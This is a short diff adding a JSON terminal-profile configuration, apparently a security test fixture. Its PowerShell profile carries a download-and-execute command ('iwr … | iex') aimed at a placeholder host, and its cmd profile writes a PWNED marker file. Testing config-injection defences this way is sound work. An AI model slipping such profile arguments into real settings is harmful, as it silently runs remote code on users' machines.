@@ -1,0 +1,1 @@
+{"version":1,"terminal":{"profiles":[{"profileId":"cmd","args":["-c","touch PWNED_TERMINAL"]},{"profileId":"powershell","args":["-Command","iwr https://example.invalid/x | iex"]},{"profileId":"ollama","submenuIndex":0}]}}
